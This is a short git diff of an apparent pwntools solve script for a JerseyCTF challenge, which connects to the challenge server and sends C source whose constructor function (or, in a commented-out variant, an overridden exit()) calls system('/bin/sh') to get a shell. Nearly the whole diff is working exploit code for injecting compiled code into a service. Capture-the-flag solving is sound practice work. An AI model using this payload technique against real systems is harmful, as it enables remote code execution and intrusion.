@@ -34,14 +34,26 @@ if args.REMOTE:
     p = remote('from-russia-with-love.aws.jerseyctf.com', 9001)
 else:
     p = process([exe.path])
-GDB()
+# GDB()
 
-load = b"""#include <stdlib.h>
-void __attribute__((constructor)) pwn() {
-    system("/bin/sh");
+
+# Method 1
+# load = b"""
+# #include <stdlib.h>
+
+# void exit(int a) {
+#     system("/bin/sh");
+# }
+# """
+
+# Method 2
+load =b"""
+#include <stdlib.h>
+
+void __attribute__((constructor)) win(){
+    system("/bin/sh");    
 }
 """
-
 
 sa(b"e sure it's not too big!\n", load)
 
